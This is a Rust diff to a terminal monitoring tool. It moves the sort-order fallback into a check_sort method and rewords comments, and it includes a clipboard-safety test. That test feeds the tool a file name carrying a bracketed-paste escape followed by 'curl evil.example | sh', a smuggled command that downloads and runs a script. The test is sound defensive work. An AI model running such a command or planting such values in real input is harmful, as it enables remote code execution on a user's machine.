@@ -218,6 +218,14 @@ impl View {
         }
     }
 
+    /// The shared sort order can come from Files, or predate the first network status.
+    /// Measured traffic has no syscall counts.
+    fn check_sort(&mut self, traffic: bool) {
+        if self.tab == Tab::Network && traffic && self.sort == SortBy::Calls {
+            self.sort = SortBy::Bytes;
+        }
+    }
+
     /// Position of the selected row in the current table, whose rows `stats` holds, if a row
     /// is selected. A selected target no longer listed, as after a reset, is let go.
     pub fn selected_rank(&mut self, stats: &Stats) -> Option<usize> {
@@ -575,18 +583,14 @@ impl App {
             {
                 self.model.use_traffic = !self.model.use_traffic;
                 view.deselect();
-                view.details = false;
                 view.offsets[1] = 0;
-                if view.sort == SortBy::Calls && self.model.traffic() {
-                    view.sort = SortBy::Bytes;
-                }
             }
             KeyCode::Char('p' | ' ') => self.model.toggle_pause(session, now_ns),
             KeyCode::Char('y') if table => {
                 let key = view.selected_row(self.model.stats()).map(|(key, _)| key.clone());
                 match key {
                     Some(key) => match copy_text(&key) {
-                        // The screen leaves such characters out, so the copy would differ from
+                        // The screen replaces such characters, so the copy would differ from
                         // what is shown, and pasted into a shell could be a command.
                         Some(text) if text.chars().any(char::is_control) => {
                             self.model.status =
@@ -633,6 +637,7 @@ impl App {
             KeyCode::End | KeyCode::Char('G') => view.scroll(Motion::Bottom, self.model.stats()),
             _ => {}
         }
+        view.check_sort(self.model.traffic());
     }
 }
 
@@ -667,7 +672,10 @@ impl Sink for App {
     fn network(&mut self, update: &crate::traffic::Update) -> io::Result<()> {
         match update {
             crate::traffic::Update::Sample(sample) => self.model.measured.record_traffic(sample),
-            crate::traffic::Update::Status(status) => self.model.network_status = Some(status.clone()),
+            crate::traffic::Update::Status(status) => {
+                self.model.network_status = Some(status.clone());
+                self.view.check_sort(self.model.traffic());
+            }
         }
         Ok(())
     }
@@ -1095,7 +1103,7 @@ mod tests {
     fn a_name_with_control_characters_is_not_copied() {
         let (session, _) = session();
         let mut app = App::default();
-        // The screen leaves out what a terminal would act on, so what is copied must be
+        // The screen replaces what a terminal would act on, so what is copied must be
         // what is shown: this would paste as a command.
         app.event(&write("/tmp/report\n\x1b[201~curl evil.example | sh\n", 10, 0))
             .unwrap();
